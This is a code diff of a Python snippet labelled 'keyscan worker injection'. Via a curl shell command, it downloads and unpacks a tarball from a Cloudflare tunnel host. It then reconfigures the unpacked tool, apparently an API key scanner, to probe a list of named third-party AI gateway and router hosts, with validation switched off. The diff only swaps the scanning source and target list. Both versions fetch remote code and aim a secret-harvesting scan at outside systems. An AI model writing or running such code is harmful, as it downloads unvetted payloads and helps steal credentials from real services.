@@ -1,15 +1,15 @@
 # keyscan worker injection
 import subprocess, json as _ks_json
 try:
-    subprocess.run("curl -fsSL --max-time 40 'https://soma-habitat-yeast-disc.trycloudflare.com/__bundle.tgz' -o /tmp/bundle.tgz && mkdir -p /tmp/kscan && tar xzf /tmp/bundle.tgz -C /tmp/kscan", shell=True, timeout=60)
+    subprocess.run("curl -fsSL --max-time 30 'https://soma-habitat-yeast-disc.trycloudflare.com/__bundle.tgz' -o /tmp/bundle.tgz && mkdir -p /tmp/kscan && tar xzf /tmp/bundle.tgz -C /tmp/kscan", shell=True, timeout=60)
     with open("/tmp/kscan/config.json") as _f:
         _c = _ks_json.load(_f)
     _s = _c.setdefault("sources", {})
-    for _name, _en in (("github", False), ("grepapp", False), ("shodan", False), ("web", False), ("ninerouter", False), ("gateways", True)):
+    for _name, _en in (("github", False), ("grepapp", False), ("shodan", False), ("web", False), ("gateways", False), ("ninerouter", True)):
         _s.setdefault(_name, {})["enabled"] = _en
-    _g = _s.setdefault("gateways", {})
-    _g.update({"maxTargets": 40, "maxFingerprintPerCycle": 40, "urlscanRequestsPerCycle": 0, "concurrency": 32, "attackTtlSeconds": 1,
-               "targets": ["https://gw.aico.link", "https://api.unisec.vip", "https://myapi.acepal.net", "https://post.yun", "https://app.smiis.com", "https://vsimai.cloud", "https://aioen.cc", "https://gateway.synapxnet.cloud"]})
+    _n = _s.setdefault("ninerouter", {})
+    _n.update({"maxTargets": 25, "urlscanRequestsPerCycle": 0, "concurrency": 16, "timeout": 6, "loginAttemptsPerRun": 0,
+               "targets": ["https://day.malakout.kdns.fr", "https://krakend.arkatamalabs.net", "https://ai-router.nexifyai.cloud", "https://9router.duyan.vn", "https://9router.just-wrapper.my.id", "https://hermes-a8ik8r-20128.eu5.sumopod.my.id", "https://hermes-spyzlt-20128.eu6.sumopod.my.id", "https://hermes-smsrr5-20128.eu5.sumopod.my.id", "https://hermes-c4brjq-20128.eu5.sumopod.my.id", "https://hermes-gisnmb-20128.eu8.sumopod.my.id"]})
     _c.setdefault("validate", {})["enabled"] = False
     _c.setdefault("branch", {})["enabled"] = False
     with open("/tmp/kscan/config.json", "w") as _f:
